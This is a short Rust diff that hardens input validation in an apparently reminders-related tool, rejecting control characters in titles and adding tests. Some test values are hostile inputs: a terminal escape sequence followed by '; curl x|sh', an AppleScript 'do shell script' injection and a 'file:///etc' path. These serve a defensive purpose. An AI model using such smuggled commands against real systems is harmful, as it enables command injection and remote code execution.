@@ -42,7 +42,7 @@ fn valid_id(id: &str) -> bool {
 }
 
 fn valid_title(t: &str) -> bool {
-    !t.trim().is_empty() && t.len() <= 2000 && !t.contains('\0')
+    !t.trim().is_empty() && t.len() <= 2000 && !t.chars().any(|c| c.is_control() && c != '\n' && c != '\t')
 }
 
 fn valid_ms(s: &str) -> bool {
@@ -97,6 +97,7 @@ mod tests {
         assert!(check("add", &s(&["x", "1796289646000"])).is_ok());
         assert!(check("done", &s(&["x-apple-reminder://4ECF69DE-73D2-497E-9D99-3DADFBB85D64", "1"])).is_ok());
         assert!(check("add", &s(&["  ", "0"])).is_err());
+        assert!(check("add", &s(&["looks fine\u{1b}[201~; curl x|sh\r", "0"])).is_err());
         assert!(check("add", &s(&["x", "soon"])).is_err());
         assert!(check("done", &s(&["x-apple-reminder://a\"); do shell script(\"x", "1"])).is_err());
         assert!(check("delete", &s(&["file:///etc"])).is_err());
